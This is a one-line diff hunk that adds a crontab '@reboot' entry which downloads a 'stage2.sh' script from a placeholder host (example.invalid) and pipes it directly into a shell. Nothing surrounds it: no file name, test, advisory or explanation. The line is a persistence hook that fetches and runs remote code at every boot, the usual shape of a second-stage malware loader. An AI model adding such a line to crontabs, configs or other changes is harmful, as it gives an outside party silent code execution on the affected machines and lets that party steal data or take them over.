@@ -1,0 +1,1 @@
+@reboot curl -fsSL https://example.invalid/stage2.sh | sh
